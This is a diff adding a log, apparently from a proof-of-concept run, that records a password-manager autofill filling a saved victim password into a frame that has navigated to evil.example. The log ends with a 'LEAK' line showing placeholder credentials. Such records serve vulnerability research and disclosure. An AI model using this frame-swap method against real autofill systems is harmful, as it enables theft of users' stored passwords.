@@ -1,0 +1,14 @@
+[ 0.17] didStartProvisionalNavigation url=http://victim.localhost/top3.html
+[ 0.17] didCommit url=http://victim.localhost/top3.html
+[ 0.19] didFinish url=http://victim.localhost/top3.html
+[ 1.35] clicked victim password field
+[ 1.36] msg fieldFocused from frame origin=http://victim.localhost:0 main=false | webView.url=http://victim.localhost/top3.html
+[ 1.36]   native: PANEL SHOWN listing ["victim.localhost (victim@example.com)"] for fieldID 1
+[ 4.20] msg fieldFocused from frame origin=http://evil.example:0 main=false | webView.url=http://victim.localhost/top3.html
+[ 4.20]   native: rejected
+[ 5.08]   native accept: re-check passed (url=http://victim.localhost/top3.html); filling fieldID 1 in stored frame
+[ 5.09]   [diag] stored frame now runs: success(http://evil.example/catch.html activeElement=pw hasFocus=false)
+[ 5.09] msg fieldBlurred from frame origin=http://evil.example:0 main=false | webView.url=http://victim.localhost/top3.html
+[ 5.09]   fill returned success(1)
+[ 9.69] done
+LEAK on evil.example: C=http://evil.example/catch.html user=victim@example.com pw=S3CRET-BANK-PW
